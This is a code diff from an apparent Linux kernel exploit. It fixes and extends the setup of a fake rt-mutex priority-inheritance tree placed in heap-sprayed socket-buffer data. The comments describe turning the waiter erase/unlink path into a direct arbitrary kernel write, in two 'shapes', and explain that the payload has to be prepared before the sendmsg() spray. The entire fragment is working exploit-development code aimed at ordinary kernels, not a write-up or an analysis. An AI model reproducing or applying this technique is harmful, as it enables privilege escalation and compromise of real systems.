@@ -716,30 +716,51 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     pi_top_task = SLIDE_INIT_TASK;
     slide_w2_pi = w2_pi;
 
-    /* poc put_direct_waiter equivalent: FOPS mode + custom target turns
-     * W0's pi-tree into the direct-write primitive:
-     *   shape0: pc=VALUE, right=0, left=TARGET  (erase: *TARGET = VALUE)
-     *   shape1: pc=TARGET-8, right=VALUE, left=0 (childless unlink write) */
-    if (payload_mode == PAGE_PAYLOAD_FOPS && pselect_custom_target) {
-      if (pselect_custom_shape == 1) {
-        if (pselect_custom_target < 8) {
-          return 0;
-        }
-        write_pc = pselect_custom_target - 8;
-        write_right = pselect_custom_value;
-        write_left = 0;
-      } else {
-        write_pc = pselect_custom_value;
-        write_right = 0;
-        write_left = pselect_custom_target;
-      }
-      waiter_task = fake_task;
-      task_group = 0;
-      pi_top_task = fake_task;
-    }
     pr_info("slide payload fake=%s base=%016zx write_pc=%016zx write_left=%016zx waiter_task=%016zx\n",
             slide_fake_noowner() ? "noowner" : "full", (size_t)payload_base,
             (size_t)write_pc, (size_t)write_left, (size_t)waiter_task);
+  }
+
+  /* poc put_direct_waiter equivalent: FOPS mode + custom target turns
+   * W0's pi-tree into the direct-write primitive:
+   *   shape0: pc=VALUE, right=0, left=TARGET  (erase: *TARGET = VALUE)
+   *   shape1: pc=TARGET-8, right=VALUE, left=0 (childless unlink write)
+   *
+   * This must run for PAGE_PAYLOAD_FOPS itself.  It used to sit inside the
+   * PAGE_PAYLOAD_SLIDE branch above, so its FOPS condition was unreachable
+   * and the reclaimed page always carried the old slide-mode links.  It also
+   * has to happen in prepare_kernel_page() BEFORE sendmsg(): rewriting
+   * skb_buf after the spray does not modify the skb data already copied into
+   * the kernel. */
+  if (payload_mode == PAGE_PAYLOAD_FOPS && pselect_custom_target) {
+    if (pselect_custom_shape == 1) {
+      if (pselect_custom_target < 8) {
+        pr_error("slide direct invalid target=%016zx for shape=1\n",
+                 (size_t)pselect_custom_target);
+        return 0;
+      }
+      write_pc = pselect_custom_target - 8;
+      write_right = pselect_custom_value;
+      write_left = 0;
+    } else if (pselect_custom_shape == 0) {
+      write_pc = pselect_custom_value;
+      write_right = 0;
+      write_left = pselect_custom_target;
+    } else {
+      pr_error("slide direct unsupported shape=%d (expected 0 or 1)\n",
+               pselect_custom_shape);
+      return 0;
+    }
+    waiter_task = fake_task;
+    task_group = 0;
+    pi_top_task = fake_task;
+    pr_info("slide direct payload prepared mode=FOPS base=%016zx shape=%d "
+            "target=%016zx value=%016zx W0=%016zx pi_pc=%016zx pi_right=%016zx "
+            "pi_left=%016zx waiter_task=%016zx lock=%016zx\n",
+            (size_t)payload_base, pselect_custom_shape,
+            (size_t)pselect_custom_target, (size_t)pselect_custom_value,
+            (size_t)fake_w0, (size_t)write_pc, (size_t)write_right,
+            (size_t)write_left, (size_t)waiter_task, (size_t)fake_lock);
   }
 
   for (size_t chunk = 0; chunk < SKB_SEND_SIZE; chunk += ORDER3_SIZE) {
